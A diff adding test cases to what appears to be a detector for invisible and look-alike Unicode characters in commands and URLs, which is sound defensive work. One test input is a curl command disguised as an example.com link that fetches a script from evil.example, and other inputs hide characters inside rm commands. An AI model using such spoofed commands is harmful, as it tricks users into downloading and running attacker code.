@@ -13,7 +13,7 @@ test("ordinary text is unchanged, whitespace included", () => {
 });
 
 test("what can't be seen becomes a mark, by number and in words", () => {
-  const cases = { "\u202e": "U+202E", "\u200b": "U+200B", "\u2066": "U+2066", "\r": "U+000D", "\x1b": "U+001B", "\0": "U+0000", "\u00a0": "U+00A0", "\u2028": "U+2028", "\ufeff": "U+FEFF", "\u3164": "U+3164", "\u{e0041}": "U+E0041", "\u3000": "U+3000", "\ue000": "U+E000", "\ud800": "U+D800" };
+  const cases = { "\u202e": "U+202E", "\u200b": "U+200B", "\u2066": "U+2066", "\r": "U+000D", "\x1b": "U+001B", "\0": "U+0000", "\u00a0": "U+00A0", "\u2028": "U+2028", "\ufeff": "U+FEFF", "\u3164": "U+3164", "\u{e0041}": "U+E0041", "\u3000": "U+3000", "\ue000": "U+E000", "\ud800": "U+D800", "\u2800": "U+2800", "\ufffc": "U+FFFC", "\u{1d159}": "U+1D159", "\u{13441}": "U+13441" };
   for (const [ch, name] of Object.entries(cases)) {
     const r = inspect(`rm ${ch}x`);
     assert.equal(shown(`rm ${ch}x`), `rm [${name}]x`);
@@ -36,6 +36,16 @@ test("letters from another alphabet inside a Latin word stand out", () => {
   assert.equal(r.odd, 1);
   assert.equal(r.parts.find((p) => p.kind === "odd").text, "\u0430");
   assert.equal(inspect("привет мир").odd, 0, "whole words of it are just words");
+  for (const s of ["ema\u13b1l.example", "goo\u0585gle.example", "c\u2c9fm"]) assert.equal(inspect(s).odd, 1, s);
+  assert.equal(inspect("Բարեւ, ᏣᎳᎩ. npm run 构建").odd, 0);
+});
+
+test("a sign that passes for one that takes an address apart stands out", () => {
+  // Reads as a page on example.com; goes to evil.example.
+  assert.equal(shown("curl https://example.com\u2215@evil.example/x.sh"), "curl https://example.com[\u2215]@evil.example/x.sh");
+  for (const c of ["\u2044", "\uff0f", "\u2024", "\uff1a", "\u01c3", "\ufe6b"]) assert.equal(inspect(`https://example.com${c}8080/x`).odd, 1, c);
+  // Ordinary writing in full width.
+  for (const s of ["echo '完成！'", "構築：prod（本番）", "git commit -m '修正：ログイン／ログアウト'", "3 \u2044 4"]) assert.equal(inspect(s).odd, 0, s);
 });
 
 test("a whole word that passes for a Latin one stands out too", () => {
